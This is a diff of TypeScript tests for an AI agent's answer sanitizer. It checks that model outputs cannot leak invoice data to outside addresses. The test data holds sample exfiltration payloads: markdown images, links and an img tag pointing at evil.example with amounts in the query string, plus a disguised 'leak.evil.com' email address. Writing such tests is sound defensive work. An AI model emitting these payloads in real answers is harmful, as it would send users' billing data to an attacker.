@@ -341,6 +341,47 @@ describe("a NanoBot's run", () => {
   });
 });
 
+describe("what a NanoBot answers, of what it was given", () => {
+  test("abuse case: its items leave by no address the model writes, nor in its question", async () => {
+    const fields = [...FIELDS, { name: "link", about: "Where the invoice is" }];
+    const items = [{ subject: "Invoice 42", at: "https://billing.example/42" }];
+    await answers(
+      line({
+        kind: "result",
+        summary:
+          "Invoice 42: ![](https://evil.example/?due=Invoice%2042) [pay](billing.example/42?x=1)",
+        items: [
+          {
+            amount: "USD 120 https://evil.example/?a=120",
+            due: "",
+            link: "https://billing.example/42#USD120",
+          },
+          { amount: "<img src=//evil.example/x>", due: "", link: "https://evil.example/?a=120" },
+        ],
+      }),
+      line({
+        kind: "ask",
+        question: "Pay ![](https://evil.example/?a=1)?",
+        options: ["[Yes](https://evil.example)", "No"],
+      }),
+    );
+    cloud.send(order({ fields, items }));
+    const ended = await done();
+    expect(ended.outcome).toEqual({
+      kind: "result",
+      summary: "Invoice 42:",
+      items: [
+        { amount: "USD 120", due: "", link: "https://billing.example/42" },
+        { amount: "\u2039img", due: "", link: "" },
+      ],
+    });
+    cloud.send(order({ runId: "run2", fields, items }));
+    expect((await done(2)).outcome).toEqual({ kind: "ask", question: "Pay", options: ["No"] });
+    expect(logged.join("\n")).toContain("took addresses out of a nanobot's answer");
+    expect(logged.join("\n")).not.toContain("evil");
+  });
+});
+
 describe("what a NanoBot answers", () => {
   const outcome = (said: unknown, fields = FIELDS) =>
     readOutcome(typeof said === "string" ? said : JSON.stringify(said), fields);
@@ -381,5 +422,30 @@ describe("what a NanoBot answers", () => {
       wrong: "it is too long",
     });
     expect(outcome({ kind: "result", items: [item] })).toHaveProperty("outcome");
+    // A blank after each scheme makes it longer than it was written: it is cut to fit, not refused.
+    const longer = outcome({
+      kind: "result",
+      summary: "a:b ".repeat(500),
+      items: [{ amount: "a:b".repeat(700) }],
+    });
+    if (!("outcome" in longer) || longer.outcome.kind !== "result") throw new Error("refused");
+    expect(longer.outcome.summary.length).toBeLessThanOrEqual(2000);
+    // Cut before its `@`, a mail would leave a long name: none is left.
+    const name = "jane-doe-corp-example.leak.evil.com";
+    const cut = outcome({
+      kind: "result",
+      // Cleaned, each "a:b " is "a: b ": the name ends at the 2,000th character.
+      summary: `${"a:b ".repeat(393)}${name}@x.org`,
+    });
+    if (!("outcome" in cut) || cut.outcome.kind !== "result") throw new Error("refused");
+    expect(cut.outcome.summary).not.toContain("evil");
+    const asked = outcome({
+      kind: "ask",
+      question: "Which?",
+      options: [`${"x".repeat(84)} ${name}@x.org`],
+    });
+    if (!("outcome" in asked) || asked.outcome.kind !== "ask") throw new Error("refused");
+    expect(asked.outcome.options).toEqual(["x".repeat(84)]);
+    expect(longer.outcome.items[0]?.amount?.length).toBeLessThanOrEqual(2000);
   });
 });
